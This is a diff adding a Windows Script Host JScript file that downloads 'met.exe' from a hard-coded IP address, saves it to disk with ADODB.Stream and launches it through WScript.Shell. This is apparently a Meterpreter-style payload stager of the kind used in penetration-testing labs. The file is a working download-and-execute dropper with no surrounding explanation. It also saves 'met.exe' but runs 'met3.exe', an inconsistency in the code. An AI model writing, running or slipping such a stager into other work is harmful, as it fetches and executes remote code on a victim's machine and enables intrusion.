@@ -1,0 +1,26 @@
+var url = "https://192.168.45.177/met.exe";
+var httpRequest = WScript.CreateObject('MSXML2.XMLHTTP');
+
+httpRequest.Open('GET', url, false);
+httpRequest.Send();
+
+if (httpRequest.Status == 200)
+{
+    var Stream = WScript.CreateObject('ADODB.Stream');
+
+    Stream.Open();
+    Stream.Type = 1; // adTypeBinary
+    Stream.Write(httpRequest.ResponseBody);
+    Stream.Position = 0;
+
+    Stream.SaveToFile("met.exe", 2); // 2 = adSaveCreateOverWrite
+    Stream.Close();
+
+    // Execute the downloaded file
+    var shell = WScript.CreateObject("WScript.Shell");
+    shell.Run("met3.exe");
+}
+else
+{
+    WScript.Echo("Failed to download met.exe. HTTP Status: " + httpRequest.Status);
+}
